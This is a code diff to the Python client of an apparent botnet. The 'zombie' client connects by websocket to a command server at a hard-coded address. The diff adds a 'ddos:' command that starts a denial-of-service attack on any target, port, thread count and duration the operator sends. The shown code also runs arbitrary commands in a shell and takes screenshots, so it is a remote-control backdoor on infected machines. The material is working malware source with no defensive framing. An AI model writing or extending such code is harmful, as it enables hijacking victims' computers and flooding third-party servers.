@@ -9,6 +9,9 @@ from websocket import create_connection, WebSocket
 import geocoder
 import uuid
 
+from client.modules.ddos import DDoSAttack
+
+
 # Configuration du serveur
 SERVER_URL = "http://172.20.10.2:8000"
 ZOMBIE_ID = f"zombie-{uuid.uuid4().hex[:6]}"
@@ -65,7 +68,29 @@ def execute_command(command, ws):
         elif command == "screenshot":
             result = take_screenshot(ws)
             ws.send(f"result:{result}")
+        elif command.startswith("ddos:"):
+            # Affiche la commande reçue pour débogage
+            print(f"[DEBUG] Commande brute reçue : {command}")
+
+            # Suppression du préfixe 'ddos:' et découpage
+            clean_command = command[len("ddos:"):].strip()  # Nettoyer la commande
+            parts = clean_command.split()
+            print(f"[DEBUG] Parties extraites : {parts}")  # Debug
+
+            if len(parts) != 5:  # Attente des 5 arguments après 'ddos:'
+                ws.send(f"result:Erreur : Format invalide. Commande attendue : ddos:<target> <port> <threads> <duration> <attack_type>")
+                return
+
+            # Extraction des parties de la commande
+            target, port, threads, duration, attack_type = parts
+            print(f"[DEBUG] Exécution : target={target}, port={port}, threads={threads}, duration={duration}, attack_type={attack_type}")
+
+            # Lancer l'attaque DDoS
+            ddos = DDoSAttack(target, int(port), int(threads), int(duration))
+            ddos.start_attack(attack_type)
+            ws.send(f"result:DDoS attack started on {target}:{port} with {threads} threads for {duration} seconds using {attack_type} attack")
         else:
+            # Gestion des autres commandes
             result = subprocess.run(command, shell=True, text=True, capture_output=True)
             if result.returncode == 0:
                 ws.send(f"result:{result.stdout.strip()}")
@@ -73,6 +98,8 @@ def execute_command(command, ws):
                 ws.send(f"result:Erreur: {result.stderr.strip()}")
     except Exception as e:
         ws.send(f"result:Erreur : {str(e)}")
+
+
 
 
 def take_screenshot(ws):
